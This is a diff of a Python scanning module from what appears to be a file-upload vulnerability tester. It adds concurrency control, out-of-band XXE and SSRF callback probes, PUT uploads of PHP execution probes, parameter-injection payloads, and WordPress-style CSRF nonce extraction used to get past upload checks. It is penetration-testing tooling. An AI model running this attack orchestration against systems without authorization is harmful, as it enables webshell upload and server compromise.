@@ -5,10 +5,13 @@
 """
 
 import asyncio
+import json
 import random
+import re
+import sys
 import uuid
-from urllib.parse import quote, urljoin
-from typing import List, Optional, Callable
+from urllib.parse import quote, urljoin, urlparse
+from typing import List, Optional, Callable, Any
 from datetime import datetime
 
 from .async_http_client import AsyncHTTPClient
@@ -29,6 +32,42 @@ from .url_guard import safe_verification_url
 from .request_template import RequestTemplate
 from .request_mutator import mutate_file
 from .request_builder import build_raw_request
+from .param_injection import (
+    collect_injectable_fields, build_param_injection_payloads, MAX_INJECTION_ITEMS,
+)
+from .http_methods import (
+    parse_options_response, build_put_target, extract_put_location,
+)
+from .app_profiles import load_app_profiles, match_app_profile, evaluate_exempt
+from .oob_verifier import OOBVerifier, create_verifier, PLATFORM_NONE
+
+
+# =============================================================================
+# M1: 并发池与速率档
+# =============================================================================
+# 三档并发（默认 conservative）。上限 20 与 MCP/GUI 约束一致；竞态攻击引擎
+# 不在本版本范围（如启用须独立二次确认），此处并发仅用于扫描提速。
+CONCURRENCY_TIERS = {"conservative": 5, "standard": 10, "aggressive": 20}
+CONCURRENCY_MAX = 20
+# 任务启动间隔（秒）。
+# 【修复 P0 节奏失控】v1.4.0 初版保守档 0.15s/任务：1200 payload × 0.15s =
+# 180s 纯启动等待（实测 level1 扫描 0.7s → 225.5s）。弱目标保护的实际价值
+# 已由并发档位（Semaphore 上限）、单请求超时、连续失败熔断三道机制承担，
+# 且 engine/Raw 均发送 Connection: close，不存在可被节奏保护的连接复用场景
+# ——该间隔只剩纯等待副作用。v1.4.1 起默认全部归零（与 v1.3.0 行为对齐），
+# 保留 _pace() 骨架以便未来需要时按"每秒新建连接数"语义重新实现。
+PACE_INTERVALS = {"conservative": 0.0, "standard": 0.0, "aggressive": 0.0}
+
+
+def normalize_concurrency(value) -> int:
+    """并发参数归一化：接受档位名或整数，钳制到 [1, CONCURRENCY_MAX]。"""
+    if isinstance(value, str):
+        value = CONCURRENCY_TIERS.get(value.strip().lower(), CONCURRENCY_TIERS["conservative"])
+    try:
+        value = int(value)
+    except (TypeError, ValueError):
+        value = CONCURRENCY_TIERS["conservative"]
+    return max(1, min(CONCURRENCY_MAX, value))
 
 
 def _cap_bytes(data: bytes, limit: int = 1_048_576) -> bytes:
@@ -85,10 +124,51 @@ class AsyncScanner:
                    smart_extensions: bool = True,  # 【新增】smart_extensions 智能后缀优选
                    resume_order_sig: str = "",  # 【新增】断点续扫的 payload 顺序签名（上轮 stop 时记录）
                    verify_ssl: bool = True,  # 【新增】TLS 证书校验开关（自签名靶场需显式关闭）
-                   log_id_base: int = 0) -> ScanResult:  # 【新增】流量日志 id 起始偏移（续扫续号，防跨轮撞号）
+                   concurrency: int = 5,  # 【M1】并发档位（conservative/standard/aggressive 或整数，上限 20）
+                   oob_config: Optional[dict] = None,  # 【M4】带外验证配置 {platform, token, api_key}
+                   use_app_profiles: bool = True,  # 【M7】L5 应用画像（WordPress/Strapi/Nextcloud）
+                   use_put_probe: bool = True,  # 【M3】OPTIONS/PUT 通道探测
+                   log_id_base: int = 0,  # 【新增】流量日志 id 起始偏移（续扫续号，防跨轮撞号）
+                   initial_finding_keys: Optional[List] = None) -> ScanResult:  # 【P2-1】上段已报漏洞键（(target, ext) 列表），续扫跨段去重
         """执行扫描"""
         self.running = True
         self._scan_nonce = uuid.uuid4().hex[:10]
+        # 【M1】并发池与速率档初始化：并发上限 20；速率随并发档位联动
+        self._concurrency = normalize_concurrency(concurrency)
+        if self._concurrency <= CONCURRENCY_TIERS["conservative"]:
+            self._pace_interval = PACE_INTERVALS["conservative"]
+        elif self._concurrency <= CONCURRENCY_TIERS["standard"]:
+            self._pace_interval = PACE_INTERVALS["standard"]
+        else:
+            self._pace_interval = PACE_INTERVALS["aggressive"]
+        self._next_launch = 0.0
+        self._consecutive_405 = 0  # 【P1-3】连续 405 熔断计数（每轮重置）
+        self._aborted = False  # 【P1-3】熔断标志：在飞任务回调前据此丢弃结果
+        # 【M4】OOB 验证器（未配置时为 None，验证段静默跳过并记一行日志）
+        self._oob: Optional[OOBVerifier] = None
+        self._oob_tokens: list = []
+        oob_cfg = dict(oob_config or {})
+        if str(oob_cfg.get("platform") or PLATFORM_NONE).lower() != PLATFORM_NONE:
+            try:
+                cand = create_verifier(
+                    platform=str(oob_cfg.get("platform")),
+                    token=str(oob_cfg.get("token") or ""),
+                    api_key=str(oob_cfg.get("api_key") or ""),
+                )
+                if cand.is_configured:
+                    self._oob = cand
+                else:
+                    if on_log_callback:
+                        on_log_callback("[OOB] 平台已指定但 token 为空，带外验证不可用，本轮跳过")
+            except Exception as oob_exc:
+                if on_log_callback:
+                    on_log_callback(f"[OOB] 初始化失败，本轮跳过带外验证: {oob_exc}")
+        # 【M7】应用画像（预检后填充）
+        self._app_profile = None
+        # 【修复 P1】画像 CSRF 头（如 WP X-WP-Nonce）在预检段提取，而 Raw 客户端
+        # 在预检段之后才创建——此前 set_header 落在 None 上全部丢失（WP 靶场
+        # 118 个 POST 全 403）。先暂存，Raw 客户端创建完成后补注入。
+        self._profile_pending_headers: dict = {}
         start_time = datetime.now()
         if max_payloads is None:
             max_payloads = self.max_payloads
@@ -120,7 +200,18 @@ class AsyncScanner:
             engine.request_counter = 0
         
         scan_result = ScanResult(target=target_url, start_time=start_time)
-        self._traffic_cb = on_traffic_callback
+        # 【M5】流量记录器：把本轮全部 TrafficLog 汇入 scan_result.traffic_history，
+        # 供报告导出（流量摘要/状态分布）与 MCP uploadranger_result 使用。
+        # v1.3.0 该字段从未被填充（仅 GUI traffic_viewer 收流），属潜在缺口。
+        def _traffic_recorder(log: TrafficLog):
+            try:
+                scan_result.traffic_history.append(log)
+            except Exception:
+                pass
+            if on_traffic_callback:
+                on_traffic_callback(log)
+
+        self._traffic_cb = _traffic_recorder
         self._traffic_update_cb = on_traffic_update_callback
         self._on_result_callback = on_result_callback
         self._on_finding_callback = on_finding_callback
@@ -142,6 +233,40 @@ class AsyncScanner:
             extra_fields.update(request_template.form_fields)
 
         profile = EnvironmentProfile()
+        # 【修复 P1】模板模式 M7 画像：此前 request_template 非 None 时整个预检段
+        # 被跳过，画像完全不生效。模板模式跳过表单发现/指纹推断是合理语义
+        # （用户明确指定请求形态），但画像匹配（认证头注入、成功字段提示、
+        # payload 策略偏好）与请求形态无关——独立补一段：补取首页做被动匹配。
+        if use_app_profiles and use_fingerprint and request_template is not None:
+            try:
+                if on_log_callback:
+                    on_log_callback("正在获取目标页面进行应用画像匹配（模板模式）...")
+                _pre_t = await asyncio.wait_for(engine.get(target_url), timeout=30)
+                _profiles_t = load_app_profiles()
+                _prof_t, _conf_t, _evid_t = match_app_profile(_profiles_t, target_url, _pre_t)
+                if _prof_t and _conf_t >= _prof_t.threshold:
+                    self._app_profile = _prof_t
+                    if on_log_callback:
+                        on_log_callback(
+                            f"[画像] 命中 L5 应用画像 {self._app_profile.to_summary()} "
+                            f"(置信度 {_conf_t:.2f}) | 证据: {'; '.join(_evid_t[:3])}")
+                    # CSRF 头注入（engine 立即生效；Raw 暂存后补注入）
+                    if str(_prof_t.csrf.get("mode")) == "header" and _prof_t.csrf.get("name"):
+                        _pat_t = str(_prof_t.csrf.get("extract_pattern") or "")
+                        _m_t = re.search(_pat_t, _pre_t.text) if _pat_t else None
+                        if _m_t:
+                            _hn_t = str(_prof_t.csrf["name"])
+                            _hv_t = next((g for g in _m_t.groups() if g), _m_t.group(1))
+                            try:
+                                engine.client.headers[_hn_t] = _hv_t
+                            except Exception:
+                                engine.headers[_hn_t] = _hv_t
+                            self._profile_pending_headers[_hn_t] = _hv_t
+                            if on_log_callback:
+                                on_log_callback(f"[画像] 已注入 {_hn_t}（页面 nonce 提取）")
+            except Exception as prof_t_exc:
+                if on_log_callback:
+                    on_log_callback(f"[画像] 模板模式画像匹配失败（跳过）: {prof_t_exc}")
         if use_fingerprint and request_template is None:
             try:
                 if on_log_callback:
@@ -251,6 +376,58 @@ class AsyncScanner:
                         on_log_callback(f"已从页面表单推断上传接口: {upload_url}  file字段={file_param}")
                     if on_log_callback and extra_fields:
                         on_log_callback(f"表单附带字段: {', '.join(list(extra_fields.keys())[:8])}")
+
+                # 【M7】L5 应用画像匹配（被动证据，不发探测请求）。
+                # 显式用户配置优先：file_param 非默认值时不覆盖字段名；
+                # 表单/JS 已发现端点时不覆盖上传地址。
+                if use_app_profiles:
+                    try:
+                        _profiles = load_app_profiles()
+                        _prof, _conf, _evid = match_app_profile(_profiles, target_url, pre)
+                        if _prof and _conf >= _prof.threshold:
+                            self._app_profile = _prof
+                            if on_log_callback:
+                                on_log_callback(
+                                    f"[画像] 命中 L5 应用画像 {self._app_profile.to_summary()} "
+                                    f"(置信度 {_conf:.2f}) | 证据: {'; '.join(_evid[:3])}"
+                                )
+                            # 端点兜底：仅在表单与 JS 推断都没找到上传地址时
+                            if picked is None and _prof.endpoints and upload_url == target_url:
+                                for _ep in _prof.endpoints:
+                                    _ep_url = urljoin(target_url, _ep["path"])
+                                    if safe_verification_url(_ep_url, target_url):
+                                        upload_url = _ep_url
+                                        if _ep.get("file_field"):
+                                            file_param = _ep["file_field"]
+                                        if on_log_callback:
+                                            on_log_callback(
+                                                f"[画像] 应用画像端点: {_ep['method']} {_ep['path']} "
+                                                f"file字段={file_param or 'raw-body'}"
+                                            )
+                                        break
+                            # file 字段名：仅当调用方仍为默认 "file" 时按画像覆盖
+                            if picked is None and _prof.file_field and (file_param or "").strip() == "file":
+                                file_param = _prof.file_field
+                            # CSRF 头注入（如 WordPress X-WP-Nonce：从页面 JSON 中提取）
+                            if str(_prof.csrf.get("mode")) == "header" and _prof.csrf.get("name"):
+                                _pat = str(_prof.csrf.get("extract_pattern") or "")
+                                _m = re.search(_pat, pre.text) if _pat else None
+                                if _m:
+                                    _hdr_name = str(_prof.csrf["name"])
+                                    # 多分组交替 pattern（如 WP 双形态 nonce）：取第一个非空组
+                                    _hdr_value = next((g for g in _m.groups() if g), _m.group(1))
+                                    try:
+                                        engine.client.headers[_hdr_name] = _hdr_value
+                                    except Exception:
+                                        engine.headers[_hdr_name] = _hdr_value
+                                    # Raw 客户端此刻尚未创建（预检段先于 Raw 创建），
+                                    # 暂存后在 Raw 创建完成后补注入
+                                    self._profile_pending_headers[_hdr_name] = _hdr_value
+                                    if on_log_callback:
+                                        on_log_callback(f"[画像] 已注入 {_hdr_name}（页面 nonce 提取）")
+                    except Exception as prof_exc:
+                        if on_log_callback:
+                            on_log_callback(f"[画像] 应用画像匹配失败（跳过）: {prof_exc}")
             except Exception as ex:
                 if on_log_callback:
                     on_log_callback(f"环境指纹预检失败（使用默认策略）: {ex}")
@@ -267,6 +444,17 @@ class AsyncScanner:
                         self._raw_client.set_header(hk, hv)
                 self._raw_client.set_header("Referer", target_url)
                 self._use_raw = True
+                # 【修复 P1】补注入画像 CSRF 头（预检段提取时 Raw 客户端尚不存在）
+                for _ph, _pv in self._profile_pending_headers.items():
+                    self._raw_client.set_header(_ph, _pv)
+                if self._profile_pending_headers and on_log_callback:
+                    on_log_callback(
+                        f"[画像] Raw 客户端补注入认证头: {', '.join(self._profile_pending_headers.keys())}")
+                # 【实测修复】php -S 等单线程服务器：httpx 连接池的空闲 keep-alive
+                # 连接会占死唯一处理槽，Raw socket 上传"接收 headers 超时(0 bytes)"。
+                # Raw 上传与 httpx 验证 GET 混用时，engine 逐请求 Connection: close，
+                # 消除空闲连接饿死问题（代价：同机靶场 QPS 略降，正确性优先）。
+                engine.client.headers["Connection"] = "close"
             except Exception as ex:
                 if on_log_callback:
                     on_log_callback(f"Raw 客户端初始化失败，回退 httpx 上传: {ex}")
@@ -277,20 +465,223 @@ class AsyncScanner:
             on_log_callback("正在生成payloads...")
         builtin_payloads = self._generate_payloads(None, selected_extensions, scan_mode, webshell_config)
         custom_payloads = self._normalize_custom_payloads(custom_payloads, selected_extensions)
+
+        # 【M4】OOB 探针 payload：SVG XXE / DOCX XXE / SVG 远程引用（SSRF 类），
+        # 全部为无害内容（只回连 OOB 域，不读本地文件不执行命令）。
+        oob_payloads: List[dict] = []
+        if self._oob is not None and self._oob.is_configured:
+            for tag in ("svgxee", "docxxee", "svgfetch"):
+                tok = self._oob.generate_token(prefix=f"ur{tag}")
+                self._oob_tokens.append((tag, tok))
+            tok_svgxee = next(t for tg, t in self._oob_tokens if tg == "svgxee")
+            tok_docx = next(t for tg, t in self._oob_tokens if tg == "docxxee")
+            tok_fetch = next(t for tg, t in self._oob_tokens if tg == "svgfetch")
+            oob_payloads = [
+                {
+                    "type": "oob_svg_xee", "ext": "svg",
+                    "filename": f"probe_{tok_svgxee}.svg",
+                    "content": self._oob.wrap_svg_xee(tok_svgxee),
+                    "desc": "OOB 探针: SVG XXE 实体回连（安全模式无害）",
+                    "source": "custom", "strategy": "oob_probe", "priority": 85,
+                },
+                {
+                    "type": "oob_docx_xee", "ext": "docx",
+                    "filename": f"probe_{tok_docx}.docx",
+                    "content": self._oob.wrap_docx_xee(tok_docx),
+                    "desc": "OOB 探针: DOCX 外部实体回连（安全模式无害）",
+                    "source": "custom", "strategy": "oob_probe", "priority": 85,
+                },
+                {
+                    "type": "oob_svg_fetch", "ext": "svg",
+                    "filename": f"probe_{tok_fetch}.svg",
+                    "content": self._oob.wrap_svg_remote_image(tok_fetch),
+                    "desc": "OOB 探针: SVG 远程引用回连（盲 SSRF 类，安全模式无害）",
+                    "source": "custom", "strategy": "oob_probe", "priority": 85,
+                },
+            ]
+            if on_log_callback:
+                on_log_callback(f"[OOB] 已注册 {len(self._oob_tokens)} 个带外探针 token（扫描结束后轮询）")
+        elif on_log_callback:
+            on_log_callback("[OOB] 未配置带外验证平台（interactsh/ceye），本轮跳过带外验证")
+
+        # 【M2】参数级注入 payload：仅在目标确实存在可注入字段时生成。
+        # 【修复 P1】模板模式不再停跑：字段来源改为模板表单字段。
+        inject_payloads: List[dict] = []
+        _m2_field_src = {}
+        if request_template is not None:
+            _m2_field_src = {
+                k: v for k, v in dict(request_template.form_fields or {}).items()
+                if not any(s in str(k).lower() for s in ("csrf", "token", "nonce", "wp"))
+            }
+        else:
+            _m2_field_src = {
+                k: v for k, v in dict(extra_fields or {}).items()
+                if not any(s in str(k).lower() for s in ("csrf", "token", "nonce", "wp"))
+            }
+        if _m2_field_src:
+            try:
+                _injectable = collect_injectable_fields(
+                    form_fields=_m2_field_src,
+                    url_query=urlparse(upload_url).query if urlparse(upload_url).query else "",
+                    explicit_fields=None,
+                    reserved=[file_param],
+                )
+                if _injectable:
+                    inject_payloads = build_param_injection_payloads(
+                        _injectable, self._scan_nonce, MAX_INJECTION_ITEMS)
+                    if on_log_callback:
+                        on_log_callback(
+                            f"[M2] 检测到 {len(_injectable)} 个可注入附加字段"
+                            f"（{', '.join(f['name'] for f in _injectable[:5])}），"
+                            f"生成 {len(inject_payloads)} 个参数注入探针"
+                        )
+            except Exception as inj_exc:
+                if on_log_callback:
+                    on_log_callback(f"[M2] 参数注入字段收集失败（跳过）: {inj_exc}")
+
+        # 【M3】OPTIONS/PUT 通道探测：探测确认支持后才追加 PUT 上传 payload。
+        # 【修复 P1】模板模式同样执行（PUT 探测与请求形态无关；PUT payload 在
+        # _test_payload 中优先于模板分支，目标路径独立构造，不受模板影响）。
+        from config import VERSION as _VERSION
+        put_payloads: List[dict] = []
+        self._put_probe_info: Optional[dict] = None
+        if use_put_probe:
+            try:
+                opts_resp = await asyncio.wait_for(engine.request("OPTIONS", target_url), timeout=10)
+                self._put_probe_info = parse_options_response(
+                    opts_resp.status_code,
+                    {k: v for k, v in opts_resp.headers.items()},
+                )
+                if self._put_probe_info.get("put_supported"):
+                    safe_content = (
+                        f"<!-- UploadRanger v{_VERSION} PUT probe nonce=UploadRanger_{self._scan_nonce} -->"
+                    ).encode()
+                    put_payloads = [
+                        {
+                            "type": "put_upload_txt", "ext": "txt", "method": "PUT",
+                            "filename": f"ur_{self._scan_nonce}.txt",
+                            "content": safe_content,
+                            "desc": "raw-body PUT 上传通道（OPTIONS 探测确认支持）",
+                            "source": "custom", "strategy": "put_upload", "priority": 80,
+                        },
+                        {
+                            "type": "put_upload_php", "ext": "php", "method": "PUT",
+                            "filename": f"ur_{self._scan_nonce}.php",
+                            "content": self._generate_exec_probe("PHP", self._scan_nonce),
+                            "desc": "raw-body PUT 脚本探针（仅回显随机标识，安全模式无害）",
+                            "source": "custom", "strategy": "put_upload", "priority": 80,
+                        },
+                    ]
+                    if on_log_callback:
+                        on_log_callback(
+                            f"[M3] OPTIONS 探测: Allow={self._put_probe_info.get('allow') or '未声明'}"
+                            f" PUT={'支持' if self._put_probe_info.get('put_supported') else '不支持'}"
+                            f" WebDAV={'是' if self._put_probe_info.get('dav') else '否'}"
+                            f"，追加 {len(put_payloads)} 个 PUT 探针"
+                        )
+                elif on_log_callback:
+                    on_log_callback(
+                        f"[M3] OPTIONS 探测: PUT 通道未启用"
+                        f"（Allow={self._put_probe_info.get('allow') or '未声明'}）"
+                    )
+            except Exception as put_exc:
+                if on_log_callback:
+                    on_log_callback(f"[M3] OPTIONS 探测失败（跳过 PUT 通道）: {put_exc}")
+
+        # 【M6】二次渲染探针：先上传干净图片回读对比，再按差异构造稳定区变体
+        render_probe_payloads: List[dict] = []
+        # 【修复 P1】模板模式同样生成（上传经 _upload_with_fallback 走模板）；
+        # 始终生成（与所选后缀无关的探测型 payload，成本低且判定价值高）
+        if True:
+            try:
+                import io as _io2
+                from PIL import Image as _PILImage2
+                _bufA = _io2.BytesIO()
+                _PILImage2.new("RGB", (16, 16),
+                               (random.randint(60, 200), random.randint(60, 200), random.randint(60, 200))
+                               ).save(_bufA, "PNG")
+                _bufB = _io2.BytesIO()
+                _PILImage2.new("RGB", (16, 16),
+                               (random.randint(60, 200), random.randint(60, 200), random.randint(60, 200))
+                               ).save(_bufB, "GIF")
+                render_probe_payloads = [
+                    {
+                        "type": "render_probe_png", "ext": "png",
+                        "filename": f"renderprobe_{self._scan_nonce}.png",
+                        "content": _bufA.getvalue(),
+                        "desc": "M6 二次渲染探针(PNG): 上传-回读-对比-构造",
+                        "source": "custom", "strategy": "render_probe", "priority": 86,
+                        "render_fmt": "png",
+                    },
+                    {
+                        "type": "render_probe_gif", "ext": "gif",
+                        "filename": f"renderprobe_{self._scan_nonce}.gif",
+                        "content": _bufB.getvalue(),
+                        "desc": "M6 二次渲染探针(GIF): 上传-回读-对比-构造",
+                        "source": "custom", "strategy": "render_probe", "priority": 86,
+                        "render_fmt": "gif",
+                    },
+                ]
+            except Exception:
+                render_probe_payloads = []
+
+        if on_log_callback:
+            on_log_callback(
+                f"v1.4.0 编排: 参数注入={len(inject_payloads)} PUT={len(put_payloads)} "
+                f"OOB={len(oob_payloads)} 渲染探针={len(render_probe_payloads)}"
+            )
+
         if strategy_mode not in {"adaptive", "full", "manual"}:
             strategy_mode = "adaptive"
         self.enable_extension_early_stop = strategy_mode == "adaptive"
 
+        # v1.4.0 编排顺序：自定义 > OOB/参数注入/PUT/渲染探针 > 内置词库，
+        # 保证 payload 上限较小时探测型条目先于双扩展名矩阵进入队列。
         if strategy_mode == "manual":
-            raw_list = custom_payloads
+            raw_list = self._merge_payloads(
+                custom_payloads, oob_payloads, inject_payloads,
+                put_payloads, render_probe_payloads)
         else:
-            # 自定义项优先，确保 payload 上限较小时也不会被内置词库挤掉。
-            raw_list = self._merge_payloads(custom_payloads, builtin_payloads)
+            raw_list = self._merge_payloads(
+                custom_payloads, oob_payloads, inject_payloads,
+                put_payloads, render_probe_payloads, builtin_payloads)
+        # 【修复 P2-8】探测型 payload（渲染/OOB/PUT 探针）此前固定 png/gif/php
+        # 后缀，不受所选后缀约束（只选 txt 仍出现 .png/.gif 结果行）。这里把
+        # 探测型条目的 ext/上传名统一归一到所选后缀集合（内容与判定逻辑不变）。
+        _sel_exts = [str(e).lstrip('.').lower() for e in (selected_extensions or []) if str(e).strip()]
+        if _sel_exts:
+            _primary = _sel_exts[0]
+            for _p in raw_list:
+                _ptype = str(_p.get("type", ""))
+                if not _ptype.startswith(("render_probe", "oob", "put")):
+                    continue
+                _pext = str(_p.get("ext", "")).lstrip('.').lower()
+                if _pext and _pext in _sel_exts:
+                    continue
+                _old_name = str(_p.get("filename") or "")
+                _stem = _old_name.rsplit('.', 1)[0] if '.' in _old_name else _old_name
+                _p["ext"] = _primary
+                if _old_name:
+                    _p["filename"] = f"{_stem}.{_primary}"
+
         if on_log_callback:
             on_log_callback(
                 f"Payload 编排: 模式={strategy_mode}，内置={len(builtin_payloads)}，"
                 f"自定义={len(custom_payloads)}，去重后={len(raw_list)}"
             )
+        # 【M6】结构注入型 polyglot 的 GD 模拟抗性自检（失败必须可见）。
+        # 实测背景：PHP GD 全量重编码（见 payloads/polyglot_builder.py 文档），
+        # 自检通过仅代表"保留元数据的管线"下存活。
+        for _chk in getattr(self, "_m6_selfcheck", []) or []:
+            if _chk.get("passed"):
+                if on_log_callback:
+                    on_log_callback(f"[M6自检] {_chk['payload']}: 特征存活 — {_chk['detail']}")
+            else:
+                if on_log_callback:
+                    on_log_callback(
+                        f"[M6自检未通过] {_chk['payload']}: {_chk['detail']}"
+                        f" → 该 payload 仅对未启用二次渲染的目标有意义（如 getimagesize 型校验）"
+                    )
         
         if strategy_mode == "adaptive" and use_fingerprint:
             if on_log_callback:
@@ -302,7 +693,42 @@ class AsyncScanner:
             selected_builtin = filter_payloads_by_profile(
                 builtin_only, profile, max_payloads, apply_disable=True, prioritize=True
             )
-            payloads = self._merge_payloads(custom_payloads, selected_builtin)[:max_payloads]
+            # 【M7】payload_profile：forbid 剔除无效策略 + prefer 前置（仅作用
+            # 于内置词库；用户自定义 payload 永远保留，显式配置优先）。
+            if self._app_profile and selected_builtin:
+                from .fingerprinter import infer_payload_strategies as _infer_tags
+                _forbid = {t.lower() for t in self._app_profile.payload_forbid}
+                _prefer = [t.lower() for t in self._app_profile.payload_prefer]
+                if _forbid:
+                    _kept, _dropped = [], []
+                    for _p in selected_builtin:
+                        try:
+                            _tags = {t.lower() for t in _infer_tags(_p)}
+                        except Exception:
+                            _tags = set()
+                        (_dropped if _tags & _forbid else _kept).append(_p)
+                    selected_builtin = _kept
+                    if on_log_callback and _dropped:
+                        on_log_callback(
+                            f"[画像:{self._app_profile.id}] forbid 剔除 {len(_dropped)} 个无效策略 payload"
+                        )
+                if _prefer:
+                    _pref_rank = {t: i for i, t in enumerate(_prefer)}
+                    def _prefer_key(_p):
+                        try:
+                            _tags = {t.lower() for t in _infer_tags(_p)}
+                        except Exception:
+                            return 500
+                        return min((_pref_rank[t] for t in _tags if t in _pref_rank), default=500)
+                    selected_builtin = sorted(selected_builtin, key=_prefer_key)
+                    if on_log_callback:
+                        on_log_callback(
+                            f"[画像] prefer 前置: {', '.join(_prefer[:4])}"
+                        )
+            # v1.4.0：source=custom 的探测组（OOB/注入/PUT/渲染探针/真自定义）
+            # 原样保留，不经指纹过滤丢弃。
+            custom_like = [p for p in raw_list if p.get("source") == "custom"]
+            payloads = self._merge_payloads(custom_like, selected_builtin)[:max_payloads]
             if on_log_callback:
                 on_log_callback(
                     f"智能策略结果: {len(payloads)} 个；环境={profile.server}/"
@@ -330,11 +756,17 @@ class AsyncScanner:
             if preferred_exts:
                 def _payload_ext(p: dict) -> str:
                     return str(p.get("ext", "")).lower().lstrip(".")
+                # 【v1.4.0 保守修正】智能优选只重排内置词库部分；source=custom
+                # 的探测组（OOB/参数注入/PUT/渲染探针/用户自定义）保持队列最前，
+                # 避免语言后缀优选把探测条目挤到 payload 上限截断线之后
+                # （实测 WordPress 真机发现：无害渲染探针被 php 后缀优选挤出队列）。
+                _custom_head = [p for p in payloads if p.get("source") == "custom"]
+                _builtin_body = [p for p in payloads if p.get("source") != "custom"]
                 # 稳定分区：语言相关扩展名的 payload 排前，其余排后，各自保持原相对顺序
-                prioritized = [p for p in payloads if _payload_ext(p) in preferred_exts]
-                rest = [p for p in payloads if _payload_ext(p) not in preferred_exts]
+                prioritized = [p for p in _builtin_body if _payload_ext(p) in preferred_exts]
+                rest = [p for p in _builtin_body if _payload_ext(p) not in preferred_exts]
                 if prioritized and rest:
-                    payloads = prioritized + rest
+                    payloads = _custom_head + prioritized + rest
                     if on_log_callback:
                         on_log_callback(
                             f"智能优选: 检测到 {getattr(profile, 'language', '')} 环境，"
@@ -344,10 +776,22 @@ class AsyncScanner:
         # 【修复 P1】payload 顺序签名：断点续扫的 resume_from 是"上一轮顺序里的位置"。
         # 重排依赖指纹结果，两轮指纹不同（目标页面变化/开关不同）时顺序不同，
         # 续扫索引会错位跳扫。签名不一致即判定顺序已变化，回退为从头扫描。
+        # 【实测修复】签名源最初用 filename/desc 原文——其中含每轮随机的
+        # nonce（ur_{uuid}.php）与 OOB token（ur-{rand}），导致"每一轮签名都
+        # 不同 → 续扫必回退从头"，用户实测"停止→续扫又从头跑、进度对不上"
+        # 即此根因。现在先把随机段归一化（本轮 nonce 与 ≥8 位连续 hex 串）
+        # 再哈希：随机成分不再影响签名，指纹/参数等真实变化仍能检出。
         try:
             import hashlib as _hashlib
+
+            def _sig_norm(text: str) -> str:
+                s = text.replace(self._scan_nonce or "", "<nonce>")
+                return re.sub(r"[0-9a-fA-F]{8,}", "<rnd>", s)
+
             order_sig_src = repr([
-                (p.get("type"), p.get("ext"), p.get("filename") or "", p.get("desc", ""))
+                (p.get("type"), p.get("ext"),
+                 _sig_norm(p.get("filename") or ""),
+                 _sig_norm(p.get("desc", "")))
                 for p in payloads
             ])
             self._order_sig = _hashlib.sha1(order_sig_src.encode("utf-8")).hexdigest()[:16]
@@ -366,6 +810,7 @@ class AsyncScanner:
                 f"本轮 Payload: {len(payloads)} 个（指纹={'开' if use_fingerprint else '关'}，"
                 f"Raw上传={'开' if self._use_raw else '关'}）"
             )
+            on_log_callback(f"[队列前10] {[p.get('type') for p in payloads[:10]]}")
         
         total = len(payloads)
         resume_from = max(0, min(int(resume_from or 0), total))
@@ -432,53 +877,102 @@ class AsyncScanner:
         skipped_exts = set()
         # 结果表保留每个 Payload 的完整证据；漏洞表按最终危险扩展名聚合，
         # 避免双扩展名矩阵把同一影响重复展示数十次。
+        # 【修复 P2-1】续扫段从上段 ScanResult.stats['finding_keys'] 接收已报漏洞键，
+        # 同一目标同一最终后缀不再重复生成 finding（此前每段新集合导致续扫漏洞数虚高）。
         reported_finding_keys = set()
+        for _k in (initial_finding_keys or []):
+            try:
+                reported_finding_keys.add(tuple(_k))
+            except TypeError:
+                pass
 
         try:
-            for i, payload in enumerate(payloads):
-                if i < resume_from:
-                    continue
-                ext = payload.get('ext', 'unknown')
-                if self.enable_extension_early_stop and ext in skipped_exts:
-                    scan_result.stats["payloads_skipped"] += 1
-                    remaining = sum(1 for p in payloads[i + 1:] if p.get('ext') == ext)
-                    if on_log_callback and remaining > 0:
-                        on_log_callback(f"[跳过] .{ext.lstrip('.')} 后缀已确认，跳过剩余 {remaining} 个 Payload")
-                    if progress_callback and (i == 0 or i == total - 1 or (i + 1) % update_interval == 0):
-                        progress_callback(f"跳过 .{ext.lstrip('.')} 后缀 ({i + 1}/{total})", int((i + 1) / total * 100))
-                    continue
-                if on_log_callback and i % 50 == 0:  # 每50个打印一次进度
-                    on_log_callback(f"测试进度: {i+1}/{total}")
-            
-                if not self.running:
-                    if on_log_callback:
-                        on_log_callback(f"扫描被停止，当前进度: {i}/{total}")
-                    # 【修复】保存当前进度以便后续恢复（附顺序签名供续扫校验）
-                    self._last_progress = i
-                    scan_result.stats["stopped"] = True
-                    scan_result.stats["next_payload_index"] = i
-                    scan_result.stats["payloads_order_sig"] = getattr(self, "_order_sig", "")
-                    break
+            # 【M1】并发池主循环：asyncio.Semaphore 限流 + 全局节奏间隔。
+            # 与串行版语义对齐点：
+            # - resume_from 之前的 payload 不进入队列（顺序签名校验保持不变）
+            # - 自适应早停：同后缀真实验证成功后，后续同后缀项在启动时跳过
+            # - 停止：stop() 置 running=False 后未启动的 worker 直接退出（不决定，
+            #   续扫索引落在第一个未决定下标），已在飞的请求等待完成
+            # - 失败熔断：连续 ≥5 个 payload 网络失败 → aborted，未启动项不再发出
+            # - log_id：engine.request_counter 为同步递增（单事件循环内原子），
+            #   并发下不撞号；GUI 回调经 Qt 信号队列化，线程安全性不变
+            concurrency = self._concurrency
+            pace_interval = self._pace_interval
+            sem = asyncio.Semaphore(concurrency)
+            pace_lock = asyncio.Lock()
+            loop = asyncio.get_running_loop()
+            decided: dict = {}            # idx -> result（None=网络失败/异常）
+            ext_skip_decided: set = set() # 因早停跳过的下标（视为已决定）
+            completed_count = 0
+            aborted = False
 
-                # 【修复】更频繁的进度更新
-                current_progress = int((i + 1) / total * 100)  # 当前进度基于已完成的比例
-                if progress_callback and (i == 0 or (i + 1) % update_interval == 0 or i == total - 1):
-                    progress_callback(f"测试 {payload.get('desc', 'unknown')} ({i+1}/{total})", current_progress)
-                    # 强制刷新UI
-                    if hasattr(progress_callback, '__self__') and hasattr(progress_callback.__self__, 'repaint'):
-                        progress_callback.__self__.repaint()
+            async def _pace():
+                """全局启动节奏：相邻任务启动至少间隔 pace_interval 秒（档位联动）。
 
-                try:
-                    # 添加超时保护，避免单个请求卡住整个扫描
-                    result = await asyncio.wait_for(
-                        self._test_payload(engine, upload_url, file_param, payload, inferred_upload_dir, extra_fields),
-                        timeout=60  # 单个请求最多60秒
-                    )
+                修复 A：睡眠分段检查 running/aborted——用户停止或熔断后
+                立即让出槽位，避免 1200 项×0.15s 的排空延迟。
+                """
+                if pace_interval <= 0:
+                    return
+                async with pace_lock:
+                    now = loop.time()
+                    wait = max(0.0, self._next_launch - now)
+                    self._next_launch = max(self._next_launch, now) + pace_interval
+                while wait > 0:
+                    if not self.running or aborted:
+                        return
+                    step = min(0.05, wait)
